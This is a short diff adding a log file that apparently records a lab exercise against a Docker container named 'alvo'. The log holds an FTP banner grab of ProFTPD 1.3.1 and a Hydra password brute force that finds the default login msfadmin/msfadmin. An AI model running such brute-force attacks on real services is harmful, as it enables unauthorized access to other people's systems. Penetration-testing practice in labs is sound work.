@@ -1,0 +1,12 @@
+== banner FTP ==
+Connection to alvo (172.18.0.2) 2121 port [tcp/iprop] succeeded!
+220 ProFTPD 1.3.1 Server (Debian) [::ffff:172.18.0.2]
+== hydra FTP ==
+Hydra v9.9 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-19 16:23:58
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 63 login tries (l:7/p:9), ~16 tries per task
+[DATA] attacking ftp://alvo:2121/
+[2121][ftp] host: alvo   misc: (null)   login: msfadmin   password: msfadmin
+1 of 1 target successfully completed, 1 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-12-19 16:24:18
